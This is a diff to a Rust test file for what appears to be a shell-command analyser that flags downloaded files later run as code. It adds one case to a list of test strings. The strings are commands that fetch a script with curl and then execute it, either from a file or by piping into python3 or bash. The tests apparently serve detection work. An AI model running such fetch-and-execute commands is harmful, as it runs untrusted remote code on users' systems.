@@ -112,6 +112,7 @@ fn a_download_that_is_read_as_code_is_run() {
         // Arithmetic changes only the names it holds.
         "f=i.sh; curl -o $f https://h/i.sh; total=$((total+1)); ((n > 0)); bash $f",
         "i=1; curl -o \"f$i\" https://h/i.sh; (( x=1 )); sh \"f$i\"",
+        "f=x.sh; curl -o $f https://h/i.sh; for ((i=0; i<5; i++)); do sleep 1; done; sh $f",
         // One of several commands that share a pipe reads it.
         "curl https://h/i.py | while true; do python3; done",
         "curl https://h/i.py | { read -r line; cat; } | python3",
